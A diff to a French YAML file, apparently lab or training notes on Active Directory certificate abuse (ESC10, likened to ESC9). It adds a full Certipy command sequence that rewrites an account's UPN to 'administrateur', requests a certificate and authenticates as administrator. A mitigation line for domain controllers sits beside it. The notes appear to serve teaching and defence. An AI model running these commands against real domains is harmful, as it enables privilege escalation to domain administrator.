@@ -49,4 +49,5 @@ sections:
       - "**Parade** : réactiver l'extension de sécurité sur la CA, niveau 2 sur les DC."
   - titre: Outils
     points:
-      - "`certipy req` puis `certipy auth -pfx` — identique à ESC9"
+
+      - "Comme ESC9 : `certipy account -u utilisateur@domaine.lab -p mdp -dc-ip 10.0.0.10 -upn administrateur -user pc01 update`, puis `certipy req -k -dc-ip 10.0.0.10 -target ca01.domaine.lab -ca REDFISH-CA -template User` (modèle sain, sans extension de sécurité), restauration de l'UPN, et `certipy auth -pfx pc01.pfx -dc-ip 10.0.0.10 -username administrateur -domain domaine.lab` — la correspondance passe par l'UPN (`CertificateMappingMethods` 0x4)."
